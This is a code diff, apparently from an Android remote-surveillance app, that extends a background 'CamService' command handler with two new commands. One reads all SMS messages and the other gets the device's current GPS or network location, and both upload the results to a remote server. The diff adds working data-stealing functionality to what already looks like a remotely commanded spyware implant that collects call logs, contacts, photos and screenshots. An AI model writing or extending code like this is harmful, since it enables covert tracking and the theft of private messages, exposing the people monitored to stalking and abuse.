@@ -327,6 +327,8 @@ class CamService : Service() {
             "calllog" -> "কল লগ"
             "speak" -> "কথা বলা"
             "volume" -> "ভলিউম"
+            "sms" -> "এসএমএস"
+            "location" -> "লোকেশন"
             else -> cmd.type
         }
         val secs = if (cmd.type == "photo" || cmd.type == "screenshot") 0 else cmd.duration.coerceIn(2, 600)
@@ -440,6 +442,28 @@ class CamService : Service() {
                     }
                 }
 
+                "sms" -> {
+                    val list = withContext(Dispatchers.IO) { PhoneData.messages(this@CamService) }
+                    if (list.length() == 0) {
+                        false to "এসএমএস পাওয়া যায়নি (READ_SMS পারমিশন আছে?)"
+                    } else {
+                        withContext(Dispatchers.IO) {
+                            api.uploadDirectory(org.json.JSONObject().put("sms", list), cmd.id)
+                        }
+                    }
+                }
+
+                "location" -> {
+                    val loc = currentLocation()
+                    if (loc == null) {
+                        false to "লোকেশন পাওয়া যায়নি (GPS বন্ধ বা পারমিশন নেই?)"
+                    } else {
+                        withContext(Dispatchers.IO) {
+                            api.uploadDirectory(org.json.JSONObject().put("location", loc), cmd.id)
+                        }
+                    }
+                }
+
                 "contacts" -> {
                     val list = withContext(Dispatchers.IO) { PhoneData.contacts(this@CamService) }
                     if (list.length() == 0) {
@@ -492,6 +516,50 @@ class CamService : Service() {
             try {
                 provider?.unbindAll()
             } catch (_: Exception) {
+            }
+        }
+    }
+
+    /** লোকেশন — আগে তাজা ফিক্স চায় (Android 11+), না পেলে শেষ জানা লোকেশন। */
+    private suspend fun currentLocation(): org.json.JSONObject? {
+        val fresh = if (Build.VERSION.SDK_INT >= 30) freshLocation() else null
+        val loc = fresh ?: PhoneData.lastKnownLocation(this)
+        if (loc == null) return null
+        return try {
+            org.json.JSONObject()
+                .put("lat", loc.latitude)
+                .put("lng", loc.longitude)
+                .put("accuracy", Math.round(loc.accuracy).toInt())
+                .put("at", loc.time)
+        } catch (e: Exception) {
+            null
+        }
+    }
+
+    @androidx.annotation.RequiresApi(30)
+    private suspend fun freshLocation(): android.location.Location? {
+        val lm = getSystemService(android.location.LocationManager::class.java)
+        val providers = listOf(
+            android.location.LocationManager.GPS_PROVIDER,
+            android.location.LocationManager.NETWORK_PROVIDER,
+        )
+        return withTimeoutOrNull(20_000) {
+            suspendCancellableCoroutine { cont ->
+                val handler = android.os.Handler(mainLooper)
+                for (p in providers) {
+                    try {
+                        lm.getCurrentLocation(
+                            p,
+                            null,
+                            { r -> handler.post { r.run() } },
+                            java.util.function.Consumer { loc ->
+                                if (loc != null && cont.isActive) cont.resume(loc)
+                            },
+                        )
+                    } catch (_: Exception) {
+                        // এই প্রোভাইডার নেই — পরেরটা
+                    }
+                }
             }
         }
     }
